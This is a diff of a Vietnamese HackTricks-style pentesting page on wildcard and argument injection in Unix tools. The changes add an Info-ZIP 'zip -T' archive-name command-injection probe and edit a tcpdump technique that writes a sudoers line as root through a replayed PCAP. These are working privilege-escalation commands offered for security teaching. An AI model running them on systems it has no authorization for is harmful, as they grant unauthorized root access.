@@ -2,9 +2,11 @@
 
 {{#include ../../banners/hacktricks-training.md}}
 
-> *Glob* (còn gọi là wildcard) **chèn đối số** xảy ra khi một tập lệnh có đặc quyền chạy tệp nhị phân Unix như `tar`, `chown`, `rsync`, `zip`, `7z`, … với wildcard không được đặt trong dấu nháy như `*`.  
-> Vì shell mở rộng wildcard **trước khi** thực thi tệp nhị phân, kẻ tấn công có thể tạo tệp trong thư mục làm việc sẽ đặt tên tệp bắt đầu bằng `-` để chúng được hiểu là **tùy chọn thay vì dữ liệu**, qua đó lén đưa vào các cờ tùy ý, thậm chí cả lệnh.<sup>[[6]](#references)</sup>
-> Trang này tổng hợp các kỹ thuật nền tảng hữu ích nhất, nghiên cứu mới đây và các phương pháp phát hiện hiện đại trong giai đoạn 2023–2025.
+> Wildcard (còn gọi là *glob*) **chèn đối số** xảy ra khi một tập lệnh có đặc quyền chạy một tệp nhị phân Unix như `tar`, `chown`, `rsync`, `zip`, `7z`, … cùng với ký tự đại diện không được đặt trong dấu nháy như `*`.  
+> Vì shell mở rộng ký tự đại diện **trước** khi thực thi tệp nhị phân, kẻ tấn công có thể tạo tệp trong thư mục làm việc có thể tạo tên tệp bắt đầu bằng `-` để chúng được diễn giải là **tùy chọn thay vì dữ liệu**, qua đó lén đưa vào các cờ tùy ý hoặc thậm chí cả lệnh.<sup>[[6]](#references)</sup>
+> Trang này tổng hợp các kỹ thuật hữu ích và nghiên cứu mới nhất đến năm 2026.
+
+Để tìm các tác vụ có đặc quyền, xem [cron và bộ hẹn giờ systemd](../processes-crontab-systemd-dbus/cron-and-systemd-timers.md). Để tìm hiểu về mức độ phơi nhiễm rsync riêng của daemon, xem [kiểm thử xâm nhập rsync](../../network-services-pentesting/873-pentesting-rsync.md).
 
 ## chown / chmod
 
@@ -107,7 +109,24 @@ Cách này vẫn hoạt động với `-- *` vì CLI của 7-Zip chấp nhận r
 
 ## zip
 
-Có hai phương thức rất hữu ích khi ứng dụng truyền tên tệp do người dùng kiểm soát cho `zip` (thông qua ký tự đại diện hoặc liệt kê tên mà không có `--`).<sup>[[2]](#references)[[3]](#references)</sup>
+### <span class="translation-source-anchor" id="archive-name-injection-in-info-zip-zip--t"></span>Chèn lệnh qua tên lưu trữ trong Info-ZIP `zip -T`
+
+Một điểm khai thác khác xuất hiện khi một trình bao bọc có đặc quyền **kiểm tra một tệp lưu trữ mang tên do kẻ tấn công đặt** bằng `zip -T`, ngay cả khi trình bao bọc truyền tên đó dưới dạng một đối số được đặt trong dấu nháy kép và không bao giờ mở rộng `*`. Các bản dựng Info-ZIP trên Unix bị ảnh hưởng sẽ nội suy đường dẫn của tệp lưu trữ vào lệnh dùng để gọi trình kiểm tra. Các ký tự đặc biệt của shell trong **tên tệp** lưu trữ—không phải mục trong tệp lưu trữ hay tùy chọn `-TT` được chèn vào—sau đó có thể thực thi dưới danh tính của trình bao bọc.<sup>[[19]](#references)[[20]](#references)</sup>
+
+Kiểm tra trạng thái bản vá của gói đã cài đặt: Debian đã khắc phục lỗi này trong `zip` 3.0-16, còn các bản vá ngược của nhà cung cấp có thể dùng phiên bản khác. Bản dựng `zip` của macOS không bị ảnh hưởng theo báo cáo ban đầu.<sup>[[19]](#references)[[21]](#references)</sup>
+
+Trong một thư mục kiểm thử dùng một lần trên bản dựng bị ảnh hưởng, phép thăm dò vô hại này tạo một tệp lưu trữ có tên tệp theo nghĩa đen chứa cú pháp shell, rồi yêu cầu `zip -T` kiểm tra tệp đó. Tệp dấu hiệu chứng minh rằng lệnh của trình kiểm tra đã được shell diễn giải; thao tác này **không** đòi hỏi phải kiểm soát nội dung của tệp lưu trữ ngoài việc tạo một tệp lưu trữ hợp lệ.<sup>[[19]](#references)[[20]](#references)</sup>
+
+```bash
+printf 'test\n' > input.txt
+zip "';id >marker;'.zip" input.txt
+zip -T "';id >marker;'.zip"
+cat marker
+```
+
+### <span class="translation-source-anchor" id="option-looking-member-filenames"></span>Tên tệp thành viên trông giống tùy chọn
+
+Có hai nguyên thủy thực tiễn khác khi một ứng dụng truyền tên tệp do người dùng kiểm soát cho `zip` (thông qua ký tự đại diện hoặc bằng cách liệt kê tên mà không có `--`). Các cách này đòi hỏi kiểm soát các đối số được truyền dưới dạng *thành viên* , thay vì đường dẫn kho lưu trữ.<sup>[[2]](#references)[[3]](#references)</sup>
 
 - Thực thi mã từ xa qua móc kiểm thử: `-T` bật chế độ “kiểm thử tệp lưu trữ” và `-TT <cmd>` thay thế chương trình kiểm thử bằng một chương trình tùy ý (dạng dài: `--unzip-command <cmd>`). Nếu có thể chèn tên tệp bắt đầu bằng `-`, hãy chia các cờ thành những tên tệp riêng biệt để cách phân tích tùy chọn ngắn hoạt động.<sup>[[2]](#references)[[3]](#references)</sup>
 
@@ -260,10 +279,10 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
 ```
 
-- Ghi nội dung tùy ý bằng cách phát lại PCAP được tạo có chủ đích qua `-r` (ví dụ: để thêm một dòng sudoers).<sup>[[3]](#references)[[18]](#references)</sup>
+- Ghi theo cấu trúc PCAP bằng cách phát lại một bản ghi bắt gói được tạo sẵn qua `-r`. Đầu ra `-w` bao gồm các tiêu đề PCAP dạng nhị phân, vì vậy đây **không** phải là cách ghi tùy ý từng byte chính xác nói chung. Một trình đọc văn bản như sudoers vẫn có thể chấp nhận dòng tải trọng ở phía sau dù từ chối tiêu đề vì cú pháp không hợp lệ; hãy xác minh hành vi của trình đọc đó trước khi dựa vào cách ghi này.<sup>[[3]](#references)[[18]](#references)</sup>
 
 <details>
-<summary>Tạo PCAP chứa chính xác payload ASCII và ghi nó với quyền root</summary>
+<summary>Phát lại PCAP có chứa một dòng sudoers</summary>
 
 ```bash
 # On attacker box: craft a UDP packet stream that carries the target line
@@ -275,6 +294,7 @@ cat sudoers | nc -u 127.0.0.1 9001; kill %1
 sudo tcpdump -c10 -w/var/cache/captures/a/ -Z root \
   -r sudoers.pcap -w /etc/sudoers.d/1111-aaaa \
   -F /var/cache/captures/filter.aaaaaaaa-aaaa-aaaa-aaaa-aaaaaaaaaaaa
+# The output begins with PCAP bytes; validate the target parser before using it.
 ```
 
 </details>
@@ -288,6 +308,8 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 ```
 
 ---
+
+
 
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
@@ -309,5 +331,7 @@ sudo tcpdump -c10 -w/var/cache/captures/a/ -V /root/root.txt \
 - [16] [Git configuration documentation](https://git-scm.com/docs/git-config)
 - [17] [Hướng dẫn sử dụng `scp` của OpenBSD](https://man.openbsd.org/scp)
 - [18] [Hướng dẫn sử dụng tcpdump(8)](https://man7.org/linux/man-pages/man8/tcpdump.8.html)
-
+- [19] [Harry Sintonen - Lệnh tiêm qua tùy chọn test của Info-ZIP](https://sintonen.fi/advisories/infozip-test-option-command-injection.txt)
+- [20] [oss-security - Tiết lộ lệnh tiêm qua tùy chọn test của Info-ZIP](https://www.openwall.com/lists/oss-security/2026/08/14/1)
+- [21] [Debian - Khắc phục lỗ hổng chèn lệnh trong Info-ZIP](https://sources.debian.org/data/main/z/zip/3.0-16/debian/patches/fix-command-injection.patch)
 {{#include ../../banners/hacktricks-training.md}}
